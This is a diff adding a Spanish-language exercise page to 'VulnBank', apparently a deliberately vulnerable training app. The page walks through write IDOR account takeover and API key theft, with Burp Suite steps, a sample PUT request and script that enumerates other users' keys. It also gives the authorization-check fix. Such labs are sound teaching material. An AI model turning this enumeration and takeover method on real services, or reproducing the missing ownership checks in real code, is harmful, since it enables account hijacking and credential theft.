@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Ejercicio 5 — IDOR de Escritura + API Key</title>
+  <link rel="stylesheet" href="/css/style.css">
+</head>
+<body>
+<nav class="navbar">
+  <div class="navbar-brand">🏦 Vuln<span>Bank</span></div>
+  <div class="navbar-user">
+    <span>👤 <strong data-user-name>…</strong> (ID: <strong data-user-id>…</strong>)</span>
+    <a href="/dashboard.html">← Dashboard</a>
+    <a href="#" onclick="logout()">Salir</a>
+  </div>
+</nav>
+
+<div class="container">
+
+  <div class="card">
+    <div class="card-header">
+      <span class="ex-badge">Ejercicio 5 · Difícil</span>
+      <h2>⚙️ IDOR de Escritura + Exfiltración de API Key</h2>
+    </div>
+
+    <div class="vuln-banner">
+      <h3>Vulnerabilidad: IDOR de escritura (Write IDOR) + robo de credenciales</h3>
+      <p>Este ejercicio expone <strong>dos vulnerabilidades</strong>:<br>
+      <strong>A)</strong> <code>PUT /api/account/{user_id}/email</code> — permite cambiar el email de
+      <em>cualquier</em> usuario sin ser él, lo que puede usarse para tomar control de cuentas ajenas.<br>
+      <strong>B)</strong> <code>GET /api/account/{user_id}/apikey</code> — devuelve la API key privada
+      de cualquier usuario sin verificar autorización.</p>
+    </div>
+
+    <div class="grid-2">
+
+      <!-- Parte A: Write IDOR -->
+      <div>
+        <div class="safe-banner">
+          <h3>A) Write IDOR — Account Takeover</h3>
+          <p>Cambia el email de otro usuario modificando el <code>user_id</code> en la petición PUT.</p>
+        </div>
+
+        <div class="form-group">
+          <label>User ID objetivo</label>
+          <input type="number" id="target-uid" value="1" min="1" max="5">
+        </div>
+        <div class="form-group">
+          <label>Nuevo email</label>
+          <input type="email" id="new-email" value="hacked@attacker.com" placeholder="hacked@attacker.com">
+        </div>
+        <div class="flex mb-1">
+          <button class="btn btn-danger" onclick="updateEmail()">Cambiar email</button>
+          <span class="tag" id="req-url-put">PUT /api/account/1/email</span>
+        </div>
+        <div id="result-write" class="result-box mt-2"></div>
+
+        <div class="mt-2">
+          <button class="btn btn-outline btn-sm" onclick="verifySettings()">
+            🔍 Verificar configuración actual
+          </button>
+          <div id="result-verify" class="result-box mt-1"></div>
+        </div>
+      </div>
+
+      <!-- Parte B: API Key theft -->
+      <div>
+        <div class="safe-banner">
+          <h3>B) Robo de API Key</h3>
+          <p>Extrae la API key privada de cualquier usuario cambiando el <code>user_id</code>.</p>
+        </div>
+
+        <div class="form-group">
+          <label>User ID objetivo (API Key)</label>
+          <input type="number" id="ak-uid" value="1" min="1" max="5">
+        </div>
+        <div class="flex mb-1">
+          <button class="btn btn-danger" onclick="getApiKey()">Obtener API Key</button>
+          <span class="tag" id="req-url-ak">GET /api/account/1/apikey</span>
+        </div>
+        <button class="btn btn-outline btn-sm" onclick="enumApiKeys()">
+          🔁 Robar todas las API Keys (1–5)
+        </button>
+        <div id="result-ak" class="result-box mt-2"></div>
+      </div>
+    </div>
+
+    <!-- Mis datos actuales -->
+    <hr class="separator">
+    <h3 style="font-size:1rem;margin-bottom:1rem">✅ Tu configuración actual</h3>
+    <div id="my-settings" class="info-grid">
+      <div class="text-muted">Cargando…</div>
+    </div>
+
+    <hr class="separator">
+
+    <div class="accordion">
+      <button class="accordion-btn" onclick="toggleAccordion(this)">
+        🔧 Instrucciones con Burp Suite — Write IDOR <span class="acc-arrow">▼</span>
+      </button>
+      <div class="accordion-body">
+        <ol>
+          <li>Cambia tu propio email desde el formulario de arriba para capturar la petición PUT legítima.</li>
+          <li>En Burp: <strong>"Send to Repeater"</strong>.</li>
+          <li>La petición se verá así:
+            <pre style="background:#e8eaf6;padding:.5rem;border-radius:4px;margin:.4rem 0">PUT /api/account/<strong>3</strong>/email HTTP/1.1
+Authorization: Bearer eyJ...
+Content-Type: application/json
+
+{"email": "nuevo@mail.com"}</pre>
+          </li>
+          <li>Cambia el número en la URL (tu user_id por el del admin: <strong>1</strong>).</li>
+          <li>Envía — el email del admin queda cambiado a lo que escribiste.</li>
+          <li>En un escenario real, esto permite solicitar un "password reset" al nuevo email y tomar control total.</li>
+        </ol>
+      </div>
+    </div>
+
+    <div class="accordion">
+      <button class="accordion-btn" onclick="toggleAccordion(this)">
+        🔧 Instrucciones con Burp Suite — API Key <span class="acc-arrow">▼</span>
+      </button>
+      <div class="accordion-body">
+        <ol>
+          <li>Haz clic en "Obtener API Key" con tu propio user ID para generar una petición GET.</li>
+          <li>Captúrala en Burp Suite y envíala al <strong>Intruder</strong>.</li>
+          <li>Marca el número del user_id como posición de payload (§1§).</li>
+          <li>Configura payload Numbers 1–5 y lanza el ataque.</li>
+          <li>Todas las respuestas 200 contienen API keys reales de cada usuario.</li>
+        </ol>
+      </div>
+    </div>
+
+    <div class="accordion">
+      <button class="accordion-btn" onclick="toggleAccordion(this)">
+        💡 Pistas <span class="acc-arrow">▼</span>
+      </button>
+      <div class="accordion-body">
+        <ul>
+          <li>Para el Write IDOR: cambia el user_id de tu sesión (ej. 3) al del admin (1) en la URL del PUT.</li>
+          <li>La API key del admin tiene el prefijo <code>sk-adm-</code>.</li>
+          <li>Después de cambiar el email del admin, podrías solicitar "olvidé mi contraseña" con ese email.</li>
+          <li>La corrección: <code>if user_id != request.current_user_id: return 403 Forbidden</code></li>
+          <li>Para Write IDORs es especialmente crítico validar la propiedad del recurso en operaciones de escritura.</li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="accordion">
+      <button class="accordion-btn" onclick="toggleAccordion(this)">
+        🏁 Objetivos del ejercicio <span class="acc-arrow">▼</span>
+      </button>
+      <div class="accordion-body">
+        <p><strong>Objetivo A:</strong> Estando autenticado como bob (ID=3), cambia el email del admin (ID=1) a <code>attacker@pwned.com</code>.</p>
+        <p class="mt-1"><strong>Objetivo B:</strong> Roba la API key del admin (ID=1) — tiene el prefijo <code>sk-adm-</code>.</p>
+        <p class="mt-1"><strong>Bonus:</strong> Enumera las API keys de todos los usuarios (IDs 1–5) en una sola pasada.</p>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script src="/js/auth.js"></script>
+<script>
+  requireAuth();
+
+  let myUid = null;
+
+  async function init() {
+    const user = await loadCurrentUser();
+    myUid = user?.id;
+    loadMySettings();
+  }
+
+  document.getElementById('target-uid').addEventListener('input', e => {
+    document.getElementById('req-url-put').textContent = `PUT /api/account/${e.target.value}/email`;
+  });
+  document.getElementById('ak-uid').addEventListener('input', e => {
+    document.getElementById('req-url-ak').textContent = `GET /api/account/${e.target.value}/apikey`;
+  });
+
+  async function loadMySettings() {
+    const uid = myUid || JSON.parse(localStorage.getItem('vulnbank_user') || '{}').user_id;
+    const { ok, data } = await apiFetch(`/api/account/${uid}/settings`);
+    const div = document.getElementById('my-settings');
+    if (!ok) { div.innerHTML = '<p class="text-muted">Error cargando configuración.</p>'; return; }
+    div.innerHTML = `
+      <div class="info-item"><label>ID</label><span>${data.id}</span></div>
+      <div class="info-item"><label>Usuario</label><span>${data.username}</span></div>
+      <div class="info-item"><label>Email actual</label><span class="sensitive">${data.email}</span></div>
+      <div class="info-item"><label>Teléfono</label><span>${data.phone}</span></div>
+    `;
+  }
+
+  async function updateEmail() {
+    const uid   = document.getElementById('target-uid').value;
+    const email = document.getElementById('new-email').value;
+    const { ok, data } = await apiFetch(`/api/account/${uid}/email`, {
+      method: 'PUT',
+      body: JSON.stringify({ email })
+    });
+    showResult('result-write', data, !ok);
+  }
+
+  async function verifySettings() {
+    const uid = document.getElementById('target-uid').value;
+    const { ok, data } = await apiFetch(`/api/account/${uid}/settings`);
+    showResult('result-verify', data, !ok);
+  }
+
+  async function getApiKey() {
+    const uid = document.getElementById('ak-uid').value;
+    const { ok, data } = await apiFetch(`/api/account/${uid}/apikey`);
+    showResult('result-ak', data, !ok);
+  }
+
+  async function enumApiKeys() {
+    const box = document.getElementById('result-ak');
+    box.className = 'result-box visible';
+    box.textContent = 'Extrayendo API Keys de usuarios 1–5...\n\n';
+    for (let i = 1; i <= 5; i++) {
+      const { ok, data } = await apiFetch(`/api/account/${i}/apikey`);
+      box.textContent += `[user_id ${i}] ${ok
+        ? `${data.username}: ${data.api_key}`
+        : `Error: ${data.error}`}\n`;
+      await new Promise(r => setTimeout(r, 120));
+    }
+  }
+
+  init();
+</script>
+</body>
+</html>
